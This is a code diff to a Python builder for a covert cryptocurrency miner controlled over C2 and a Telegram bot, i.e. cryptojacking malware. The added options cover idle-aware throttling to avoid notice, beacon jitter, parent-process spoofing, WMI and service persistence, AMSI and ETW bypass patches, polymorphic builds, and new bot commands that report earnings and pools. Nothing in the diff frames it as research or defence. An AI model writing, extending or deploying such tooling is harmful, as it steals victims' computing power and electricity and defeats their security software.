@@ -29,10 +29,18 @@ def build_cfg(a):
         ],
         'tgToken': a.tg_token or '', 'tgChat': a.tg_chat or '',
         'c2': a.c2 or '', 'webhook': a.webhook or '',
-        'gpuMode': a.gpu_mode, 'gpuThreads': a.gpu_threads, 'gpuIntensity': a.gpu_intensity,
+        'gpuMode': a.gpu_mode, 'rigpass': a.rigpass or '', 'rigid': a.rigid or '', 'cudaUrl': a.cuda_url or '', 'gpuThreads': a.gpu_threads, 'gpuIntensity': a.gpu_intensity,
         'gpuWorksize': a.gpu_worksize, 'cudaBlocks': a.cuda_blocks,
         'cpuDisabled': bool(a.cpu_disabled), 'gpuCuda': bool(a.cuda_plugin),
-        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune, 'poly': not a.no_poly, 'tgApi': a.tg_api or 'https://api.telegram.org',
+        'updateUrl': a.update_url or '', 'updateEvery': a.update_every, 'stallRestarts': a.stall_restarts, 'autoTune': not a.no_auto_tune,
+        'adaptive': bool(a.adaptive), 'adaptiveIdleFull': a.adaptive_idle_full,
+        'adaptiveIdleLow': a.adaptive_idle_low, 'adaptiveCpuMax': a.adaptive_cpu_max,
+        'adaptiveTempMax': a.adaptive_temp_max, 'jitter': a.jitter,
+        'spoofPpid': bool(a.spoof_ppid), 'wmiPersist': bool(a.wmi_persist),
+        'svcPersist': bool(a.svc_persist), 'amsiBypass': bool(a.amsi),
+        'etwBypass': bool(a.etw), 'c2Signed': bool(a.c2_sign),
+        'nicehash': bool(a.nicehash), 'gpuAffinity': bool(a.gpu_affinity),
+        'cudaBfactor': a.cuda_bfactor, 'cudaBsleep': a.cuda_bsleep, 'poly': not a.no_poly, 'tgApi': a.tg_api or 'https://api.telegram.org',
     }
     if a.hours:
         lo, hi = a.hours.split('-'); cfg['activeFrom'], cfg['activeTo'] = int(lo), int(hi)
@@ -294,12 +302,35 @@ def main():
     ap.add_argument('--tg-api', default=None, help='override Telegram API base (proxy/testing)')
     ap.add_argument('--no-poly', action='store_true', help='disable polymorphic mutation')
     ap.add_argument('--seed', type=int, default=None, help='deterministic poly seed')
+    ap.add_argument('--adaptive', dest='adaptive', action='store_true', default=True, help='adaptive throttle (default on)')
+    ap.add_argument('--no-adaptive', dest='adaptive', action='store_false')
+    ap.add_argument('--adaptive-idle-full', type=int, default=300, help='idle secs before full power')
+    ap.add_argument('--adaptive-idle-low', type=int, default=45, help='idle secs below which we throttle')
+    ap.add_argument('--adaptive-cpu-max', type=int, default=35, help='cpu %% above which we throttle')
+    ap.add_argument('--adaptive-temp-max', type=int, default=72, help='gpu/cpu temp above which we throttle')
+    ap.add_argument('--jitter', type=int, default=40, help='beacon interval jitter %% (0=off)')
+    ap.add_argument('--rigpass', default=None, help='pool password / worker')
+    ap.add_argument('--rigid', default=None, help='pool rig-id')
+    ap.add_argument('--nicehash', action='store_true', help='nicehash nonce/extranonce')
+    ap.add_argument('--gpu-affinity', action='store_true', help='OpenCL amd affinity=KawPow')
+    ap.add_argument('--cuda-url', default=None, help='override cuda plugin zip url')
+    ap.add_argument('--cuda-bfactor', type=int, default=6)
+    ap.add_argument('--cuda-bsleep', type=int, default=25)
+    ap.add_argument('--no-spoof-ppid', dest='spoof_ppid', action='store_false', default=True, help='spawn miner via Start-Process instead of WMI')
+    ap.add_argument('--no-wmi-persist', dest='wmi_persist', action='store_false', default=True)
+    ap.add_argument('--no-svc-persist', dest='svc_persist', action='store_false', default=True)
+    ap.add_argument('--no-amsi', dest='amsi', action='store_false', default=True)
+    ap.add_argument('--etw', action='store_true', help='also patch EtwEventWrite (noisier to AV)')
+    ap.add_argument('--c2-sign', dest='c2_sign', action='store_true', default=True, help='require HMAC-signed C2 (default on)')
+    ap.add_argument('--no-c2-sign', dest='c2_sign', action='store_false')
+    ap.add_argument('--c2-key', default=None, help='shared HMAC key for C2 signing')
     ap.add_argument('--no-auto-tune', action='store_true', help='disable VRAM-based GPU auto-tune')
     a = ap.parse_args()
 
     cfg  = build_cfg(a)
     asm  = build_patch_asm()
     if asm: cfg['asmB64'] = asm
+    if a.c2_key: cfg['c2Key'] = a.c2_key
     poly = render(cfg, a.seed)
     if cfg.get('tgToken'):
         try:
@@ -351,6 +382,8 @@ def register_tg_commands(tok):
         {"command": "threads",   "description": "threads <5-100> percent"},
         {"command": "gpu",       "description": "gpu off|cpu|opencl|cuda|hybrid|auto"},
         {"command": "uninstall", "description": "remove everything"},
+        {"command": "earnings",  "description": "estimated daily USD/XMR"},
+        {"command": "pools",     "description": "list failover pools"},
         {"command": "help",      "description": "list commands"},
     ]
     body = json.dumps({"commands": cmds}).encode()
